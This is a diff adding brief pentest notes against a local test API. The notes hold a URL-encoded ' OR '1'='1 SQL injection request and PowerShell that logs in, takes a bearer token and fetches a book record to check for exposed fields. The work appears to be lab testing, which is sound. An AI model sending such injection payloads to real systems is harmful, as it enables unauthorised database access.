@@ -1,0 +1,34 @@
+.\venv\Scripts\Activate.ps1  
+
+###sql_injection
+http://localhost:5000/users/v1/fuzzer1
+http://localhost:5000/users/v1/%27%20OR%20%271%27%3D%271
+
+
+#####sensitive field exposure 
+$loginBody = @{
+    username = "fuzzerA1"
+    password = "pass4"
+} | ConvertTo-Json
+
+$login = Invoke-RestMethod `
+    -Method Post `
+    -Uri "http://localhost:5000/users/v1/login" `
+    -ContentType "application/json" `
+    -Body $loginBody
+
+$token = $login.auth_token
+
+###
+$headers = @{
+    Authorization = "Bearer $token"
+}
+
+$response = Invoke-RestMethod `
+    -Method Get `
+    -Uri "http://localhost:5000/books/v1/book99" `
+    -Headers $headers
+
+$response | ConvertTo-Json -Depth 10
+
+
